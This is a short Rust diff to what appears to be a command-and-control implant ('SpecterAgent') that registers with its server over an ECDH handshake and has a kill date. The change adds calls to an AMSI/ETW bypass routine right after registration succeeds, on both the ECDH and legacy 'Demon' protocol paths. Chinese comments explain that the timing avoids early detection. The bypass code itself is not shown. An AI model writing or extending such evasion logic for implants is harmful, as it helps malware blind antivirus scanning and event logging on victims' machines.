@@ -103,7 +103,11 @@ impl SpecterAgent {
             let mut last_err: Option<SpecterError> = None;
             for attempt in 1..=INIT_HANDSHAKE_MAX_ATTEMPTS {
                 match self.ecdh_init_handshake().await {
-                    Ok(()) => return self.run_ecdh_loop().await,
+                    Ok(()) => {
+                        // 注册成功后再改宿主进程的 AMSI/ETW 入口，避免启动即暴露。
+                        self.apply_amsi_etw_bypass();
+                        return self.run_ecdh_loop().await;
+                    }
                     Err(e) => {
                         warn!(
                             agent_id = format_args!("0x{:08X}", self.agent_id),
@@ -155,6 +159,9 @@ impl SpecterAgent {
         if let Some(e) = last_err {
             return Err(e);
         }
+
+        // 传统 Demon 协议同样在首次注册成功后应用绕过补丁。
+        self.apply_amsi_etw_bypass();
 
         loop {
             // ── Kill-date check ─────────────────────────────────────────
